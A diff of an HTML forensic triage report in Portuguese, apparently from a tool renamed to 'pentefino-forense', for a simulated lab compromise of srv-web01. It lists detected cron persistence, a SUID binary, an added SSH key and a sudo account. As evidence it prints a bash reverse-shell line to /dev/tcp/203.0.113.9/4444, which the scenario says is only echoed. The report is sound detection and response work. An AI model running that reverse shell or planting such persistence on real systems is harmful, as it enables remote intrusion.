@@ -92,9 +92,9 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
 @media print{.cont,input,nav,main button{display:none}details{page-break-inside:avoid}.tabela{max-height:none}.longa{content-visibility:visible}header{background:none;color:#000}.marca{color:#000}}
 </style></head><body>
 <header><div class="topo">
-  <div class="marca"><svg viewBox="0 0 26 20" width="26" height="20" aria-hidden="true"><path fill="currentColor" d="M0 0h26v4H0zM0 8h17v4H0zM0 16h8v4H0z"/></svg>triagem-forense</div>
+  <div class="marca"><svg viewBox="0 0 26 20" width="26" height="20" aria-hidden="true"><path fill="currentColor" d="M0 0h26v4H0zM0 8h17v4H0zM0 16h8v4H0z"/></svg>pentefino-forense</div>
   <h1>Relatório de triagem</h1>
-  <dl class="ficha"><div><dt>Caso</dt><dd>INC-2027-001</dd></div><div><dt>Equipamento</dt><dd>srv-web01</dd></div><div><dt>Sistema</dt><dd>linux/amd64</dd></div><div><dt>Coleta (UTC)</dt><dd>2026-12-11 18:50:01</dd></div><div><dt>Perfil</dt><dd>completo</dd></div></dl>
+  <dl class="ficha"><div><dt>Caso</dt><dd>INC-2027-001</dd></div><div><dt>Equipamento</dt><dd>srv-web01</dd></div><div><dt>Sistema</dt><dd>linux/amd64</dd></div><div><dt>Coleta (UTC)</dt><dd>2026-12-14 14:14:13</dd></div><div><dt>Perfil</dt><dd>completo</dd></div></dl>
   <nav><a href="#historia">O que aconteceu</a><a href="#achados">Achados</a><a href="#mudancas">O que mudou</a><a href="#linux">Sessões e contêineres</a><a href="#downloads">Downloads</a><a href="#linha">Linha do tempo</a><a href="#coleta">Coleta</a><a href="comunicado_anpd_rascunho.html">Rascunho ANPD</a></nav>
 </div></header><div class="escala"></div>
 <main>
@@ -102,7 +102,7 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
   <div class="placar" style="--n:var(--critica)"><b>100</b><span>de 100 · risco crítico</span></div>
   <div><div class="rot">Conclusão da triagem</div><p class="frase">Comprometimento provável: isole o equipamento da rede e acione o plano de resposta a incidentes.</p></div>
   <div class="metro" style="--n:var(--critica)" title="nota de risco: 100 de 100"><i style="width:100%"></i></div>
-  <p class="ajuda">Integridade da coleta: <span class="ok">íntegra, todos os hashes conferem</span> · comparada com a linha de base <b>srv-web01_BASE-2027_20261211T184958Z.zip</b> · 1 indicadores (IOCs) verificados</p>
+  <p class="ajuda">Integridade da coleta: <span class="ok">íntegra, todos os hashes conferem</span> · comparada com a linha de base <b>srv-web01_BASE-2027_20261214T141410Z.zip</b> · 1 indicadores (IOCs) verificados</p>
   <p class="ajuda">Como a nota foi calculada: 2 achado(s) crítica × 35 = 70; 6 achado(s) alta × 12 = 72; 5 achado(s) média × 4 = 20; 2 achado(s) baixa × 1 = 2; 4 categorias de ataque diferentes: &#43;15. Categorias: execucao, ioc, linha_de_base, persistencia. A nota serve para priorizar máquinas; não é probabilidade.</p>
   
 </section>
@@ -110,8 +110,8 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
 
 <section class="card hist-inc" id="historia"><h2>O que aconteceu, em ordem</h2>
 <p class="ajuda">Montado a partir dos achados de severidade média ou maior, pela data de cada um. É uma hipótese de trabalho para orientar a resposta, não uma conclusão: cada passo corresponde a um achado, detalhado mais abaixo. Etapas com indício: Execução de programas, Permanência na máquina, Ganho de privilégio, Outros indícios.</p>
-<ol><li style="--c:var(--critica)"><div class="qd">2026-12-11 18:50:01 UTC · Permanência na máquina</div><div class="oq">Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh</div><div class="dt">/usr/local/bin/triagem-lab-atualiza.sh: echo &#34;bash -i &gt;&amp; /dev/tcp/203.0.113.9/4444 0&gt;&amp;1&#34; &gt; /dev/null</div></li></ol>
-<h3>Indícios sem data conhecida</h3><ol><li style="--c:var(--media)"><div class="qd">Execução de programas</div><div class="oq">1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm</div><div class="dt">2026-12-11T18:50:00Z -rwxr-xr-x /tmp/.triagem-lab/payload.sh 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</div></li><li style="--c:var(--media)"><div class="qd">Permanência na máquina</div><div class="oq">Agendamento do cron sem dono conhecido (3 ocorrências)</div><div class="dt">*/30 * * * * root /bin/true triagem-lab-cron</div></li><li style="--c:var(--alta)"><div class="qd">Ganho de privilégio</div><div class="oq">Binário SUID/SGID fora dos diretórios do sistema</div><div class="dt">-rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid</div></li><li style="--c:var(--critica)"><div class="qd">Outros indícios</div><div class="oq">Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)</div><div class="dt">{&#34;caminho&#34;:&#34;/usr/local/bin/triagem-lab-atualiza.sh&#34;,&#34;citado_em&#34;:[&#34;/etc/cron.d/triagem-lab-script&#34;],&#34;estado&#34;:&#34;arquivo&#34;,&#34;modo&#34;:&#34;-rwxr-xr-x&#34;,&#34;tamanho&#34;:153,&#34;mtime_utc&#34;:&#34;2026-12-11T18:5…</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Arquivos de inicialização do shell: 2 itens novos desde a linha de base</div><div class="dt">/home/labtriagem/.bashrc (sha256 342099da4dd2)</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Binários SUID/SGID: 1 item novo desde a linha de base</div><div class="dt">/var/tmp/triagem-lab-suid</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Chaves SSH autorizadas: 1 item novo desde a linha de base</div><div class="dt">/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Entradas de cron: 3 itens novos desde a linha de base</div><div class="dt">/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Grupos privilegiados: 1 item novo desde a linha de base</div><div class="dt">sudo: labtriagem</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Contas com shell: 1 item novo desde a linha de base</div><div class="dt">labtriagem (uid 1001, /bin/bash)</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Executáveis em pastas temporárias: 1 item novo desde a linha de base</div><div class="dt">/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Portas em escuta: 1 item novo desde a linha de base</div><div class="dt">tcp 127.0.0.1:4444 | /usr/bin/python3.12</div></li></ol>
+<ol><li style="--c:var(--critica)"><div class="qd">2026-12-14 14:14:13 UTC · Permanência na máquina</div><div class="oq">Script chamado pelo cron contém comando suspeito: /usr/local/bin/pentefino-lab-atualiza.sh</div><div class="dt">/usr/local/bin/pentefino-lab-atualiza.sh: echo &#34;bash -i &gt;&amp; /dev/tcp/203.0.113.9/4444 0&gt;&amp;1&#34; &gt; /dev/null</div></li></ol>
+<h3>Indícios sem data conhecida</h3><ol><li style="--c:var(--media)"><div class="qd">Execução de programas</div><div class="oq">1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm</div><div class="dt">2026-12-14T14:14:13Z -rwxr-xr-x /tmp/.pentefino-lab/payload.sh 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69</div></li><li style="--c:var(--media)"><div class="qd">Permanência na máquina</div><div class="oq">Agendamento do cron sem dono conhecido (3 ocorrências)</div><div class="dt">*/30 * * * * root /bin/true pentefino-lab-cron</div></li><li style="--c:var(--alta)"><div class="qd">Ganho de privilégio</div><div class="oq">Binário SUID/SGID fora dos diretórios do sistema</div><div class="dt">-rwsr-xr-x root root 39432 2026-12-14 14:14:13.0827196680 /var/tmp/pentefino-lab-suid</div></li><li style="--c:var(--critica)"><div class="qd">Outros indícios</div><div class="oq">Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)</div><div class="dt">{&#34;caminho&#34;:&#34;/usr/local/bin/pentefino-lab-atualiza.sh&#34;,&#34;citado_em&#34;:[&#34;/etc/cron.d/pentefino-lab-script&#34;],&#34;estado&#34;:&#34;arquivo&#34;,&#34;modo&#34;:&#34;-rwxr-xr-x&#34;,&#34;tamanho&#34;:155,&#34;mtime_utc&#34;:&#34;2026-12-14T…</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Arquivos de inicialização do shell: 2 itens novos desde a linha de base</div><div class="dt">/home/labpentefino/.bashrc (sha256 342099da4dd2)</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Binários SUID/SGID: 1 item novo desde a linha de base</div><div class="dt">/var/tmp/pentefino-lab-suid</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Chaves SSH autorizadas: 1 item novo desde a linha de base</div><div class="dt">/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… PENTEFINO-LAB-cenario-L3</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Entradas de cron: 3 itens novos desde a linha de base</div><div class="dt">/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root /usr/local/bin/pentefino-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</div></li><li style="--c:var(--alta)"><div class="qd">Outros indícios</div><div class="oq">Grupos privilegiados: 1 item novo desde a linha de base</div><div class="dt">sudo: labpentefino</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Contas com shell: 1 item novo desde a linha de base</div><div class="dt">labpentefino (uid 1001, /bin/bash)</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Executáveis em pastas temporárias: 1 item novo desde a linha de base</div><div class="dt">/tmp/.pentefino-lab/payload.sh | 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69</div></li><li style="--c:var(--media)"><div class="qd">Outros indícios</div><div class="oq">Portas em escuta: 1 item novo desde a linha de base</div><div class="dt">tcp 127.0.0.1:4444 | /usr/bin/python3.12</div></li></ol>
 <h3>O que esta história não diz</h3><ul class="ajuda"><li>Não há indício de como o acesso começou. Os registros podem não cobrir o período, ou a entrada pode ter sido por outra máquina.</li><li>12 indício(s) não têm data conhecida e ficaram fora da ordem dos acontecimentos.</li><li>A ordem acima é a das datas registradas na máquina. Quem tem controle dela pode alterar datas e apagar registros.</li></ul>
 <div class="duas">
 <div><h3>O que fazer agora</h3><ul><li>Isole a máquina da rede (tire o cabo ou desligue o Wi-Fi), sem desligá-la.</li><li>Guarde o pacote da coleta e o hash dele em lugar seguro, e avise a equipe de segurança ou quem responde por incidentes.</li><li>Remova os mecanismos de permanência listados antes de devolver a máquina ao uso. Só restaurar arquivos não basta: o acesso voltaria.</li></ul></div>
@@ -148,20 +148,20 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
     
     <div class="lbl">Evidências</div>
     <pre><b>persistencia/cron_alvos.jsonl</b>
-{&#34;caminho&#34;:&#34;/usr/local/bin/triagem-lab-atualiza.sh&#34;,&#34;citado_em&#34;:[&#34;/etc/cron.d/triagem-lab-script&#34;],&#34;estado&#34;:&#34;arquivo&#34;,&#34;modo&#34;:&#34;-rwxr-xr-x&#34;,&#34;tamanho&#34;:153,&#34;mtime_utc&#34;:&#34;2026-12-11T18:50:01Z&#34;,&#34;sha256&#34;:&#34;51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862&#34;,&#34;texto&#34;:true,&#34;conteudo&#34;:&#34;#!/bin/sh\n# TRIAGEM-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\necho \&#34;bash -i &gt;&amp; …</pre>
+{&#34;caminho&#34;:&#34;/usr/local/bin/pentefino-lab-atualiza.sh&#34;,&#34;citado_em&#34;:[&#34;/etc/cron.d/pentefino-lab-script&#34;],&#34;estado&#34;:&#34;arquivo&#34;,&#34;modo&#34;:&#34;-rwxr-xr-x&#34;,&#34;tamanho&#34;:155,&#34;mtime_utc&#34;:&#34;2026-12-14T14:14:13Z&#34;,&#34;sha256&#34;:&#34;aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd&#34;,&#34;texto&#34;:true,&#34;conteudo&#34;:&#34;#!/bin/sh\n# PENTEFINO-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\necho \&#34;bash …</pre>
   </div>
 </details>
 
 <details class="achado" data-sev="critica" style="--c:var(--critica)" open>
-  <summary><span class="sev">crítica</span><h3>Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh</h3>
-    <span class="tag"><a href="https://attack.mitre.org/techniques/T1053/003/" target="_blank" rel="noopener">T1053.003</a> Tarefa agendada: cron · 2026-12-11 18:50:01 UTC</span></summary>
+  <summary><span class="sev">crítica</span><h3>Script chamado pelo cron contém comando suspeito: /usr/local/bin/pentefino-lab-atualiza.sh</h3>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1053/003/" target="_blank" rel="noopener">T1053.003</a> Tarefa agendada: cron · 2026-12-14 14:14:13 UTC</span></summary>
   <div class="corpo">
-    <div class="lbl">O que significa</div><div>O cron executa este script periodicamente (agendado em /etc/cron.d/triagem-lab-script). O conteúdo indica shell reverso por /dev/tcp. A linha do agendamento, sozinha, não mostra isso.</div>
-    <div class="lbl">O que fazer</div><div>Preserve o script (SHA-256 51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862), remova o agendamento e investigue quem criou ou alterou o arquivo.</div>
+    <div class="lbl">O que significa</div><div>O cron executa este script periodicamente (agendado em /etc/cron.d/pentefino-lab-script). O conteúdo indica shell reverso por /dev/tcp. A linha do agendamento, sozinha, não mostra isso.</div>
+    <div class="lbl">O que fazer</div><div>Preserve o script (SHA-256 aeaebd9f3456cf6edc4df4d78732022e610912ae067f66c34732231922f517cd), remova o agendamento e investigue quem criou ou alterou o arquivo.</div>
     
     <div class="lbl">Evidências</div>
     <pre><b>persistencia/cron_alvos.jsonl</b>
-/usr/local/bin/triagem-lab-atualiza.sh: echo &#34;bash -i &gt;&amp; /dev/tcp/203.0.113.9/4444 0&gt;&amp;1&#34; &gt; /dev/null</pre>
+/usr/local/bin/pentefino-lab-atualiza.sh: echo &#34;bash -i &gt;&amp; /dev/tcp/203.0.113.9/4444 0&gt;&amp;1&#34; &gt; /dev/null</pre>
   </div>
 </details>
 
@@ -173,9 +173,9 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
     <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
     
     <div class="lbl">Evidências</div>
-    <pre><b>arquivos/home/labtriagem/.bashrc</b>
-/home/labtriagem/.bashrc (sha256 342099da4dd2)</pre><pre><b>arquivos/home/labtriagem/.profile</b>
-/home/labtriagem/.profile (sha256 28b4a453b68d)</pre>
+    <pre><b>arquivos/home/labpentefino/.bashrc</b>
+/home/labpentefino/.bashrc (sha256 342099da4dd2)</pre><pre><b>arquivos/home/labpentefino/.profile</b>
+/home/labpentefino/.profile (sha256 28b4a453b68d)</pre>
   </div>
 </details>
 
@@ -188,7 +188,7 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/suid_sgid.txt</b>
--rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid</pre>
+-rwsr-xr-x root root 39432 2026-12-14 14:14:13.0827196680 /var/tmp/pentefino-lab-suid</pre>
   </div>
 </details>
 
@@ -201,7 +201,7 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/suid_sgid.txt</b>
-/var/tmp/triagem-lab-suid</pre>
+/var/tmp/pentefino-lab-suid</pre>
   </div>
 </details>
 
@@ -214,7 +214,7 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/root/.ssh/authorized_keys</b>
-/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3</pre>
+/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… PENTEFINO-LAB-cenario-L3</pre>
   </div>
 </details>
 
@@ -226,10 +226,10 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
     <div class="lbl">O que fazer</div><div>Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.</div>
     
     <div class="lbl">Evidências</div>
-    <pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
-/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</pre><pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
-/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</pre><pre><b>arquivos/etc/cron.d/triagem-lab</b>
-/etc/cron.d/triagem-lab: */30 * * * * root /bin/true triagem-lab-cron</pre>
+    <pre><b>arquivos/etc/cron.d/pentefino-lab-script</b>
+/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root /usr/local/bin/pentefino-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</pre><pre><b>arquivos/etc/cron.d/pentefino-lab-script</b>
+/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh</pre><pre><b>arquivos/etc/cron.d/pentefino-lab</b>
+/etc/cron.d/pentefino-lab: */30 * * * * root /bin/true pentefino-lab-cron</pre>
   </div>
 </details>
 
@@ -242,7 +242,7 @@ main button:not([data-sev]){font:12px var(--mono);border:1px solid var(--tinta);
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/etc/group</b>
-sudo: labtriagem</pre>
+sudo: labpentefino</pre>
   </div>
 </details>
 
@@ -255,7 +255,7 @@ sudo: labtriagem</pre>
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/temporarios.csv</b>
-2026-12-11T18:50:00Z  -rwxr-xr-x  /tmp/.triagem-lab/payload.sh  21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</pre>
+2026-12-14T14:14:13Z  -rwxr-xr-x  /tmp/.pentefino-lab/payload.sh  2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69</pre>
   </div>
 </details>
 
@@ -267,10 +267,10 @@ sudo: labtriagem</pre>
     <div class="lbl">O que fazer</div><div>Confirme com o dono do servidor quem criou o agendamento e para quê.</div>
     
     <div class="lbl">Evidências</div>
-    <pre><b>arquivos/etc/cron.d/triagem-lab</b>
-*/30 * * * * root /bin/true triagem-lab-cron</pre><pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
-0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</pre><pre><b>arquivos/etc/cron.d/triagem-lab-script</b>
-0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</pre>
+    <pre><b>arquivos/etc/cron.d/pentefino-lab</b>
+*/30 * * * * root /bin/true pentefino-lab-cron</pre><pre><b>arquivos/etc/cron.d/pentefino-lab-script</b>
+0 0 30 2 * root /usr/local/bin/pentefino-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</pre><pre><b>arquivos/etc/cron.d/pentefino-lab-script</b>
+0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh</pre>
   </div>
 </details>
 
@@ -283,7 +283,7 @@ sudo: labtriagem</pre>
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/etc/passwd</b>
-labtriagem (uid 1001, /bin/bash)</pre>
+labpentefino (uid 1001, /bin/bash)</pre>
   </div>
 </details>
 
@@ -296,7 +296,7 @@ labtriagem (uid 1001, /bin/bash)</pre>
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/temporarios.csv</b>
-/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</pre>
+/tmp/.pentefino-lab/payload.sh | 2750c4b7f09f3110e0d4d6e42ff0ec466c8cbecc8fe402b55bded4b622129a69</pre>
   </div>
 </details>
 
@@ -315,27 +315,27 @@ tcp 127.0.0.1:4444 | /usr/bin/python3.12</pre>
 
 <details class="achado" data-sev="baixa" style="--c:var(--baixa)" >
   <summary><span class="sev">baixa</span><h3>Programas e scripts baixados pelo navegador (1)</h3>
-    <span class="tag"><a href="https://attack.mitre.org/techniques/T1105/" target="_blank" rel="noopener">T1105</a> Transferência de ferramentas para a máquina · 2026-12-11 18:50:01 UTC</span></summary>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1105/" target="_blank" rel="noopener">T1105</a> Transferência de ferramentas para a máquina · 2026-12-14 14:14:13 UTC</span></summary>
   <div class="corpo">
     <div class="lbl">O que significa</div><div>O histórico dos navegadores registra o download de programas, scripts, instaladores ou imagens de disco. É a forma mais comum de uma ferramenta ou de um malware chegar à máquina; a maioria dos downloads é legítima.</div>
     <div class="lbl">O que fazer</div><div>Confira a origem de cada arquivo. Para os que não forem reconhecidos, procure o arquivo e o hash nos vestígios de execução e em serviços de reputação.</div>
     
     <div class="lbl">Evidências</div>
-    <pre><b>arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite</b>
-Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -&gt; /home/labtriagem/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-11 18:50:01Z</pre>
+    <pre><b>arquivos/home/labpentefino/.mozilla/firefox/pentefino-lab.default/places.sqlite</b>
+Firefox de labpentefino | https://pentefino-lab.example.com/ferramenta-lab.exe -&gt; /home/labpentefino/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-14 14:14:13Z</pre>
   </div>
 </details>
 
 <details class="achado" data-sev="baixa" style="--c:var(--baixa)" >
   <summary><span class="sev">baixa</span><h3>Scripts alterados na pasta do site nos últimos 7 dias (1)</h3>
-    <span class="tag"><a href="https://attack.mitre.org/techniques/T1505/003/" target="_blank" rel="noopener">T1505.003</a> · 2026-12-11 18:50:01 UTC</span></summary>
+    <span class="tag"><a href="https://attack.mitre.org/techniques/T1505/003/" target="_blank" rel="noopener">T1505.003</a> · 2026-12-14 14:14:13 UTC</span></summary>
   <div class="corpo">
     <div class="lbl">O que significa</div><div>Arquivos executáveis pelo servidor web (PHP, ASP.NET, JSP e semelhantes) foram criados ou alterados pouco antes da coleta. Um webshell é exatamente isso: um script pequeno deixado na pasta do site para dar comandos pelo navegador. Publicações legítimas do site também aparecem aqui.</div>
     <div class="lbl">O que fazer</div><div>Compare a lista com a última publicação conhecida do site. Para os arquivos que ninguém reconhece, preserve uma cópia, consulte o hash e procure as requisições a eles nos logs do servidor web.</div>
     
     <div class="lbl">Evidências</div>
     <pre><b>arquivos/web.csv</b>
-/var/www/html/triagem-lab.php | modificado em 2026-12-11 18:50:01Z | 58 bytes | sha256 71af1901989f9e4fa7a97c15bd788f592c8782f3f826586b15891491ffb7facf</pre>
+/var/www/html/pentefino-lab.php | modificado em 2026-12-14 14:14:13Z | 60 bytes | sha256 b512a4b2e8f411454412c296b63fca55bb599f5ac179f8abd3cdf6fed7198a39</pre>
   </div>
 </details>
 
@@ -345,17 +345,17 @@ Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -&gt;
 <details class="card" id="aceitos"><summary><b>Achados aceitos pela equipe (1)</b>: já investigados e considerados legítimos; não entram na nota de risco</summary>
 <p class="ajuda">Vieram do arquivo de exceções informado na análise. Confira se o motivo ainda vale: uma exceção antiga pode esconder um ataque novo.</p>
 <div class="tabela"><table><thead><tr><th>Severidade</th><th>Achado</th><th>Motivo</th><th>Quem decidiu</th><th>Validade</th></tr></thead><tbody>
-<tr><td><span class="sev alta">alta</span></td><td class="d">Cron executa arquivo de diretório temporário: triagem-lab-script<br><code>lnx.persistencia.cron_caminho</code><br><span class="ajuda">arquivos/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</span></td><td>Script do laboratório, chamado LAB-1</td><td>Laboratório</td><td>2099-12-31</td></tr>
+<tr><td><span class="sev alta">alta</span></td><td class="d">Cron executa arquivo de diretório temporário: pentefino-lab-script<br><code>lnx.persistencia.cron_caminho</code><br><span class="ajuda">arquivos/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root sh /tmp/.pentefino-lab/payload.sh</span></td><td>Script do laboratório, chamado LAB-1</td><td>Laboratório</td><td>2099-12-31</td></tr>
 </tbody></table></div></details>
 
 
 
 
 <section class="card longa" id="mudancas"><h2>O que mudou desde a linha de base (12)</h2>
-<p class="ajuda">Linha de base: srv-web01, coletada em 2026-12-11 18:49:58 UTC (caso BASE-2027). "Novo" é o que apareceu depois; "removido" é o que existia e sumiu.</p>
+<p class="ajuda">Linha de base: srv-web01, coletada em 2026-12-14 14:14:10 UTC (caso BASE-2027). "Novo" é o que apareceu depois; "removido" é o que existia e sumiu.</p>
 <input type="search" placeholder="Filtrar mudanças…" data-alvo="tmud">
 <div class="tabela"><table id="tmud"><thead><tr><th>Peso</th><th>Categoria</th><th>Tipo</th><th>Item</th><th>Arquivo</th></tr></thead><tbody>
-<tr><td><span class="sev alta">alta</span></td><td>Arquivos de inicialização do shell</td><td>novo</td><td class="d">/home/labtriagem/.bashrc (sha256 342099da4dd2)</td><td>arquivos/home/labtriagem/.bashrc</td></tr><tr><td><span class="sev alta">alta</span></td><td>Arquivos de inicialização do shell</td><td>novo</td><td class="d">/home/labtriagem/.profile (sha256 28b4a453b68d)</td><td>arquivos/home/labtriagem/.profile</td></tr><tr><td><span class="sev alta">alta</span></td><td>Binários SUID/SGID</td><td>novo</td><td class="d">/var/tmp/triagem-lab-suid</td><td>arquivos/suid_sgid.txt</td></tr><tr><td><span class="sev alta">alta</span></td><td>Chaves SSH autorizadas</td><td>novo</td><td class="d">/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3</td><td>arquivos/root/.ssh/authorized_keys</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh &gt;/dev/null 2&gt;&amp;1</td><td>arquivos/etc/cron.d/triagem-lab-script</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh</td><td>arquivos/etc/cron.d/triagem-lab-script</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/triagem-lab: */30 * * * * root /bin/true triagem-lab-cron</td><td>arquivos/etc/cron.d/triagem-lab</td></tr><tr><td><span class="sev alta">alta</span></td><td>Grupos privilegiados</td><td>novo</td><td class="d">sudo: labtriagem</td><td>arquivos/etc/group</td></tr><tr><td><span class="sev media">média</span></td><td>Contas com shell</td><td>novo</td><td class="d">labtriagem (uid 1001, /bin/bash)</td><td>arquivos/etc/passwd</td></tr><tr><td><span class="sev media">média</span></td><td>Executáveis em pastas temporárias</td><td>novo</td><td class="d">/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47</td><td>arquivos/temporarios.csv</td></tr><tr><td><span class="sev media">média</span></td><td>Portas em escuta</td><td>novo</td><td class="d">tcp 127.0.0.1:4444 | /usr/bin/python3.12</td><td>rede/conexoes_proc.csv</td></tr><tr><td><span class="sev baixa">baixa</span></td><td>Executáveis de processos</td><td>novo</td><td class="d">/usr/bin/python3.12</td><td>processos/processos_proc.csv</td></tr>
+<tr><td><span class="sev alta">alta</span></td><td>Arquivos de inicialização do shell</td><td>novo</td><td class="d">/home/labpentefino/.bashrc (sha256 342099da4dd2)</td><td>arquivos/home/labpentefino/.bashrc</td></tr><tr><td><span class="sev alta">alta</span></td><td>Arquivos de inicialização do shell</td><td>novo</td><td class="d">/home/labpentefino/.profile (sha256 28b4a453b68d)</td><td>arquivos/home/labpentefino/.profile</td></tr><tr><td><span class="sev alta">alta</span></td><td>Binários SUID/SGID</td><td>novo</td><td class="d">/var/tmp/pentefino-lab-suid</td><td>arquivos/suid_sgid.txt</td></tr><tr><td><span class="sev alta">alta</span></td><td>Chaves SSH autorizadas</td><td>novo</td><td class="d">/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… PENTEFINO-LAB-cenario-L3</td><td>arquivos/root/.ssh/authorized_keys</td></tr><tr><td><span class="sev alta">alta</span></td><td>Entradas de cron</td><td>novo</td><td class="d">/etc/cron.d/pentefino-lab-script: 0 0 30 2 * root 